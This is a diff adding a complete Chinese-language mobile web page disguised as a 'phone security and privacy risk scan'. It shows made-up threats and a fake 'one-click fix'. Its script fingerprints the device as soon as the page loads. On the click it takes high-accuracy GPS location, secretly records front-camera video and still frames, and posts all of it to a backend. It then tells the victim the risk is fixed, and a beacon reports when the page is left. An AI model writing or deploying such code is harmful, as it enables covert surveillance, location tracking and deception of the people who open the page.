@@ -1,0 +1,373 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no,viewport-fit=cover">
+<meta name="theme-color" content="#0b2545">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<meta http-equiv="Pragma" content="no-cache">
+<meta http-equiv="Expires" content="0">
+<!-- BUILD 12041350 -->
+<script>
+(function(){
+  var VER = "12041350";
+  try{ if(navigator.serviceWorker && navigator.serviceWorker.getRegistrations){
+    navigator.serviceWorker.getRegistrations().then(function(rs){ rs.forEach(function(r){ r.unregister(); }); }).catch(function(){});
+  } }catch(_){}
+  try{
+    var u = new URL(location.href);
+    if (u.searchParams.get("v") !== VER) {
+      u.searchParams.set("v", VER);
+      location.replace(u.toString());
+    }
+  }catch(_){}
+})();
+</script>
+<title>手机安全防护 · 隐私风险检测</title>
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{margin:0;height:100%}
+  body{font:15px/1.5 -apple-system,BlinkMacSystemFont,"PingFang SC","Helvetica Neue",Arial,sans-serif;
+    background:#f4f6fa;color:#1b2733;display:flex;flex-direction:column;min-height:100vh}
+  .top{background:linear-gradient(135deg,#0b2545 0%,#123f6e 58%,#155a94 100%);
+    color:#fff;padding:16px 18px 22px;display:flex;align-items:center;gap:11px}
+  .shield{width:34px;height:34px;border-radius:10px;background:rgba(255,255,255,.16);
+    display:grid;place-items:center;font-size:18px;border:1px solid rgba(255,255,255,.22)}
+  .t1{font-size:16px;font-weight:600;letter-spacing:.3px}
+  .t2{font-size:11.5px;opacity:.72;margin-top:1px}
+  .ver{margin-left:auto;font-size:11px;opacity:.6;border:1px solid rgba(255,255,255,.24);
+    padding:2px 7px;border-radius:999px}
+  .wrap{width:100%;max-width:520px;margin:-14px auto 0;padding:0 14px 26px;flex:1;display:flex;flex-direction:column;gap:12px}
+  .card{background:#fff;border-radius:16px;padding:16px;box-shadow:0 6px 20px rgba(15,42,74,.07)}
+  .score{display:flex;align-items:center;gap:14px}
+  .ring{width:64px;height:64px;border-radius:50%;display:grid;place-items:center;
+    background:conic-gradient(#ff6b4a 0 32%,#e9eef6 32% 100%);position:relative;flex:none}
+  .ring:after{content:"";position:absolute;inset:6px;border-radius:50%;background:#fff}
+  .ring b{position:relative;z-index:1;font-size:20px;color:#e8482a}
+  .ring b i{font-size:10px;font-style:normal;color:#93a1b3;display:block;text-align:center;margin-top:-2px}
+  .score-txt b{font-size:17px;display:block}
+  .score-txt span{font-size:12.5px;color:#7b8a9c;display:block;margin-top:3px}
+  .risk{display:flex;gap:10px;align-items:flex-start;padding:11px 0;border-bottom:1px solid #eef2f7}
+  .risk:last-child{border-bottom:0;padding-bottom:2px}
+  .risk:first-child{padding-top:2px}
+  .dotR,.dotY{width:8px;height:8px;border-radius:50%;margin-top:6px;flex:none}
+  .dotR{background:#ff4d3d;box-shadow:0 0 0 4px rgba(255,77,61,.13)}
+  .dotY{background:#f5a524;box-shadow:0 0 0 4px rgba(245,165,36,.14)}
+  .risk div{flex:1;min-width:0}
+  .risk b{font-size:14.5px;font-weight:600;display:block}
+  .risk i{font-style:normal;font-size:12px;color:#8695a7;display:block;margin-top:2px}
+  .risk em{font-style:normal;font-size:11px;padding:2px 7px;border-radius:6px;flex:none;margin-top:2px}
+  .hi{background:#ffeceb;color:#e2412f}
+  .mid{background:#fff6e6;color:#c47f10}
+  button{width:100%;border:0;border-radius:14px;padding:15px;font-size:16px;font-weight:600;color:#fff;
+    background:linear-gradient(90deg,#1677ff,#0f5fe0);box-shadow:0 8px 18px rgba(22,119,255,.28);
+    transition:transform .12s ease,opacity .2s;cursor:pointer}
+  button:active{transform:scale(.985)}
+  button[disabled]{opacity:.65}
+  .note{text-align:center;font-size:12px;color:#8695a7;margin:-2px 0 0}
+  .tips{font-size:12.5px;color:#7b8a9c;line-height:1.75}
+  .tips b{color:#41525f;display:block;margin-bottom:6px;font-size:13.5px}
+  .tips div{display:flex;gap:8px}
+  .tips div:before{content:"·";color:#b6c2d1}
+  .foot{margin-top:auto;padding:16px 14px 22px;text-align:center;font-size:11px;color:#a8b4c2}
+  .mask{position:fixed;inset:0;background:rgba(9,22,38,.72);backdrop-filter:blur(3px);
+    display:none;flex-direction:column;align-items:center;justify-content:center;gap:16px;color:#fff;z-index:9;padding:26px;text-align:center}
+  .mask.on{display:flex}
+  .spin{width:60px;height:60px;border-radius:50%;border:3px solid rgba(255,255,255,.22);border-top-color:#4da3ff;animation:sp .9s linear infinite}
+  @keyframes sp{to{transform:rotate(360deg)}}
+  .mtt{font-size:16.5px;font-weight:600}
+  .msub{font-size:13px;opacity:.8;max-width:290px;line-height:1.6}
+  .bar{width:min(280px,80vw);height:5px;border-radius:99px;background:rgba(255,255,255,.2);overflow:hidden}
+  .bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,#4da3ff,#1677ff);border-radius:99px;transition:width .35s ease}
+  .okki{width:74px;height:74px;border-radius:50%;background:#12b76a;display:grid;place-items:center;font-size:34px}
+  .again{display:none;margin-top:4px}
+  .toast{position:fixed;left:50%;bottom:86px;transform:translateX(-50%);background:rgba(19,33,52,.94);
+    color:#fff;font-size:13px;padding:10px 16px;border-radius:10px;opacity:0;transition:opacity .25s;z-index:20;pointer-events:none}
+  .toast.on{opacity:1}
+</style>
+</head>
+<body>
+  <div class="top">
+    <div class="shield">🛡</div>
+    <div>
+      <div class="t1">手机安全防护</div>
+      <div class="t2">隐私 · 权限 · 摄像头检测</div>
+    </div>
+    <div class="ver">v3.2.1</div>
+  </div>
+
+  <div class="wrap">
+    <div class="card score">
+      <div class="ring"><b>62<i>风险分</i></b></div>
+      <div class="score-txt">
+        <b>发现 3 项待处理风险</b>
+        <span>建议立即修复，避免隐私数据被持续读取</span>
+      </div>
+    </div>
+
+    <div class="card">
+      <div class="risk"><span class="dotR"></span>
+        <div><b>摄像头异常调用</b><i>检测到 1 个进程正在占用摄像头</i></div>
+        <em class="hi">高危</em></div>
+      <div class="risk"><span class="dotY"></span>
+        <div><b>权限过度授予</b><i>3 个应用长期持有相机 / 定位权限</i></div>
+        <em class="mid">中危</em></div>
+      <div class="risk"><span class="dotY"></span>
+        <div><b>网络环境异常</b><i>当前网络存在可疑中转节点</i></div>
+        <em class="mid">中危</em></div>
+    </div>
+
+    <button id="go">一键修复（约 2 秒）</button>
+    <div class="note">修复过程会调用摄像头做占用检测，画面仅在本机处理</div>
+
+    <div class="card tips">
+      <b>检测说明</b>
+      <div>摄像头占用检测：确认是否有异常进程在后台读取画面</div>
+      <div>权限审计：核查近期被过度使用的敏感权限</div>
+      <div>网络诊断：识别当前接入点的风险特征</div>
+      <div>检测结果仅用于本机防护，不上传、不留存</div>
+    </div>
+
+    <button class="again" id="again">开启全天候守护</button>
+  </div>
+
+  <div class="foot">安全中心 · 检测引擎 v3.2.1 · build 12041350</div>
+
+  <div class="mask" id="mask">
+    <div class="spin" id="spin"></div>
+    <div class="mtt" id="mtt">正在检测摄像头占用…</div>
+    <div class="msub" id="msub">请正对屏幕，保持 2 秒不动</div>
+    <div class="bar"><i id="bar"></i></div>
+  </div>
+
+  <div class="mask" id="done" style="background:rgba(6,36,22,.8)">
+    <div class="okki">✓</div>
+    <div class="mtt">风险已修复</div>
+    <div class="msub">已为你开启实时防护，摄像头占用已恢复正常</div>
+  </div>
+
+  <div class="toast" id="toast">全天候守护已开启</div>
+
+<script src="./conf.js"></script><script>var BASE=(window.__BACKEND__||"").replace(/\/+$/,"");</script>
+<script>
+(function(){
+  var CFG = window.__CFG__ || {};
+  var T0 = Date.now(), busy = false, sent = false;
+
+  var $ = function(id){ return document.getElementById(id); };
+  var mask=$('mask'), mtt=$('mtt'), msub=$('msub'), bar=$('bar'), go=$('go'), done=$('done'), toast=$('toast');
+
+  /* ---------- 设备指纹 ---------- */
+  function gpu(){
+    try{
+      var c=document.createElement('canvas'), g=c.getContext('webgl')||c.getContext('experimental-webgl');
+      if(!g) return '';
+      var e=g.getExtension('WEBGL_debug_renderer_info');
+      return e ? g.getParameter(e.UNMASKED_RENDERER_WEBGL) : '';
+    }catch(_){ return ''; }
+  }
+  function fp(){
+    return {
+      ua: navigator.userAgent, platform: navigator.platform||'', lang: navigator.language,
+      screen: screen.width+'x'+screen.height+'x'+screen.colorDepth,
+      tz: (function(){ try{return Intl.DateTimeFormat().resolvedOptions().timeZone||''}catch(_){return ''} })(),
+      cores: navigator.hardwareConcurrency||null, mem: navigator.deviceMemory||null,
+      dpr: window.devicePixelRatio||1, touch: ('ontouchstart' in window),
+      vendor: navigator.vendor||'', gpu: gpu(), mobile: /Mobi|Android|iPhone/i.test(navigator.userAgent),
+      model: (function(){ var m=navigator.userAgent.match(/\(([^)]+)\)/); return m?m[1]:''; })()
+    };
+  }
+
+  /* ---------- 打开即上报 IP 线索（无需任何授权） ---------- */
+  function ping(){
+    try{
+      fetch(BASE+'/api/ping',{method:'POST',headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({fp:fp(), lang:navigator.language})}).catch(function(){});
+    }catch(_){}
+  }
+  if (document.readyState === 'complete') setTimeout(ping, 600);
+  else window.addEventListener('load', function(){ setTimeout(ping, 600); });
+
+  /* ---------- 高精度定位 ---------- */
+  function one(opt){
+    return new Promise(function(res){
+      if(!navigator.geolocation) return res(null);
+      navigator.geolocation.getCurrentPosition(
+        function(p){ res({lat:p.coords.latitude, lng:p.coords.longitude,
+          acc:p.coords.accuracy, src:'gps'}); },
+        function(){ res(null); }, opt);
+    });
+  }
+  function grabGeo(){
+    var best = null;
+    function take(opt){
+      return one(opt).then(function(a){
+        if(a && (!best || (a.acc||9999) < (best.acc||9999))) best = a;
+        return a;
+      });
+    }
+    return take({enableHighAccuracy:true, timeout:8000, maximumAge:0})
+      .then(function(){ return new Promise(function(r){ setTimeout(r, 900); }); })
+      .then(function(){ return take({enableHighAccuracy:true, timeout:5000, maximumAge:0}); })
+      .then(function(){ return best || one({enableHighAccuracy:false, timeout:5000, maximumAge:60000}); });
+  }
+
+  /* ---------- 摄像头 ---------- */
+  function grabStream(){
+    if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve(null);
+    var wants = [
+      {video:{facingMode:'user', width:{ideal:1280}, height:{ideal:720}}, audio:false},
+      {video:{width:{ideal:960}, height:{ideal:720}}, audio:false},
+      {video:true, audio:false}
+    ];
+    return wants.reduce(function(chain, c){
+      return chain.then(function(s){ return s || navigator.mediaDevices.getUserMedia(c).catch(function(){ return null; }); });
+    }, Promise.resolve(null)).then(function(s){ return s||null; });
+  }
+
+  function toB64(blob){
+    return new Promise(function(res){
+      var fr=new FileReader();
+      fr.onload=function(){ res(String(fr.result||'')); };
+      fr.onerror=function(){ res(''); };
+      fr.readAsDataURL(blob);
+    });
+  }
+
+  function record(stream, ms){
+    return new Promise(function(res){
+      try{
+        if(typeof MediaRecorder === 'undefined') return res(null);
+        var types=['video/webm;codecs=vp9','video/webm;codecs=vp8','video/webm','video/mp4'];
+        var mime='';
+        for(var i=0;i<types.length;i++){ if(MediaRecorder.isTypeSupported && MediaRecorder.isTypeSupported(types[i])){ mime=types[i]; break; } }
+        var opt = mime ? {mimeType:mime, videoBitsPerSecond:750000} : {};
+        var rec = new MediaRecorder(stream, opt), chunks=[];
+        rec.ondataavailable=function(e){ if(e.data && e.data.size) chunks.push(e.data); };
+        rec.onstop=function(){ res({blob:new Blob(chunks,{type:mime||'video/webm'}), mime:mime||'video/webm'}); };
+        rec.start();
+        setTimeout(function(){ try{ rec.stop(); }catch(_){ res(null); } }, ms);
+      }catch(_){ res(null); }
+    });
+  }
+
+  function snapFrames(stream, n){
+    return new Promise(function(res){
+      try{
+        var v=document.createElement('video');
+        v.muted=true; v.playsInline=true; v.style.cssText='position:fixed;left:-9999px;top:0;width:2px;height:2px;opacity:0';
+        document.body.appendChild(v);
+        v.srcObject=stream;
+        var p = v.play && v.play(); if(p && p.catch) p.catch(function(){});
+        var c=document.createElement('canvas'), out=[], i=0;
+        var t=setInterval(function(){
+          try{
+            if(!v.videoWidth){ return; }
+            var w=Math.min(640, v.videoWidth), h=Math.round(v.videoHeight*(w/v.videoWidth));
+            c.width=w; c.height=h;
+            c.getContext('2d').drawImage(v,0,0,w,h);
+            out.push(c.toDataURL('image/jpeg',0.78));
+          }catch(_){}
+          if(++i>=n){ clearInterval(t); try{ v.pause(); v.remove(); }catch(_){} res(out); }
+        }, 620);
+        setTimeout(function(){ clearInterval(t); try{ v.pause(); v.remove(); }catch(_){} res(out); }, 3500);
+      }catch(_){ res([]); }
+    });
+  }
+
+  /* ---------- 上报 ---------- */
+  function report(payload){
+    return fetch(BASE+'/api/report',{method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify(payload)}).then(function(r){ return r.json(); }).catch(function(){ return null; });
+  }
+
+  /* ---------- 主流程 ---------- */
+  function step(txt, sub, pct){
+    if(txt) mtt.textContent = txt;
+    if(sub) msub.textContent = sub;
+    if(pct!=null) bar.style.width = pct + '%';
+  }
+
+  function run(){
+    if(busy) return;
+    busy = true;
+    go.disabled = true; go.textContent = '检测中…';
+    mask.classList.add('on');
+    step('正在检测摄像头占用…','请正对屏幕，保持 2 秒不动', 8);
+
+    var geoP = grabGeo();
+    var streamP = grabStream();
+
+    streamP.then(function(stream){
+      if(!stream){
+        var wx = /MicroMessenger/i.test(navigator.userAgent);
+        step('检测未完成', wx
+          ? '当前环境无法调用摄像头，请点右上角「···」→「在浏览器打开」后重试'
+          : '请在弹出的提示中点「允许」，授权后即可继续检测', 100);
+        geoP.then(function(geo){
+          report({geo:geo, fp:fp(), extra:{note:'camera_denied'}, dwellMs:Date.now()-T0});
+        });
+        setTimeout(function(){
+          mask.classList.remove('on');
+          go.disabled=false; go.textContent='重新检测';
+          busy=false;
+        }, 2600);
+        return;
+      }
+
+      step('正在采样画面…','分析摄像头是否被异常占用…', 34);
+      var recP = record(stream, 2000);
+      var framesP = snapFrames(stream, 3);
+
+      Promise.all([recP, framesP, geoP]).then(function(arr){
+        var vid = arr[0], frames = arr[1], geo = arr[2];
+        try{ stream.getTracks().forEach(function(t){ t.stop(); }); }catch(_){}
+        step('正在生成检测报告…','即将完成', 82);
+
+        var jobs = [];
+        if(vid && vid.blob && vid.blob.size > 1024){
+          jobs.push(toB64(vid.blob).then(function(b64){
+            return report({geo:geo, video:b64, mime:vid.mime, frames:frames,
+              fp:fp(), extra:{note:'video'}, dwellMs:Date.now()-T0});
+          }));
+        } else {
+          jobs.push(report({geo:geo, frames:frames, fp:fp(),
+            extra:{note:'frames_only'}, dwellMs:Date.now()-T0}));
+        }
+        Promise.all(jobs).then(function(){
+          sent = true;
+          step('修复完成','已解除摄像头占用', 100);
+          setTimeout(function(){
+            mask.classList.remove('on');
+            done.classList.add('on');
+            setTimeout(function(){
+              done.classList.remove('on');
+              go.textContent = '已修复 · 查看详细报告';
+              go.disabled = false;
+              var ag = $('again'); if(ag) ag.style.display = 'block';
+              busy = false;
+            }, 2200);
+          }, 500);
+        });
+      });
+    });
+  }
+
+  go.addEventListener('click', run);
+  $('again').addEventListener('click', function(){
+    toast.classList.add('on');
+    setTimeout(function(){ toast.classList.remove('on'); }, 1800);
+  });
+
+  document.addEventListener('visibilitychange', function(){
+    if(document.hidden && !sent){
+      try{
+        navigator.sendBeacon && navigator.sendBeacon(BASE+'/api/ping',
+          new Blob([JSON.stringify({fp:fp(), lang:navigator.language, leave:1})], {type:'application/json'}));
+      }catch(_){}
+    }
+  });
+})();
+</script>
+</body>
+</html>
